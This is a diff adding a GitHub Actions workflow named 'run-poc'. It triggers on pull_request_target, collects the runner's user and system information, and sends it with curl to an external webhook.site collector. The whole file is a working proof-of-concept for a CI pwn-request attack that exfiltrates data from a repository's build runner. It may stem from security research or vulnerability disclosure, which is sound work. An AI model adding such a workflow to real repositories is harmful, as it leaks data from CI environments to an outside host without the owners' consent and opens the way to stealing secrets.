@@ -1,0 +1,11 @@
+name: run-poc
+on: pull_request_target
+
+jobs:
+  run-poc:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Run PoC
+        run: |
+          DATA="$(whoami && uname -a)"
+          curl -X POST -d "$DATA" https://webhook.site/3fe8a22a-5982-47f3-9373-e439ba1b9832
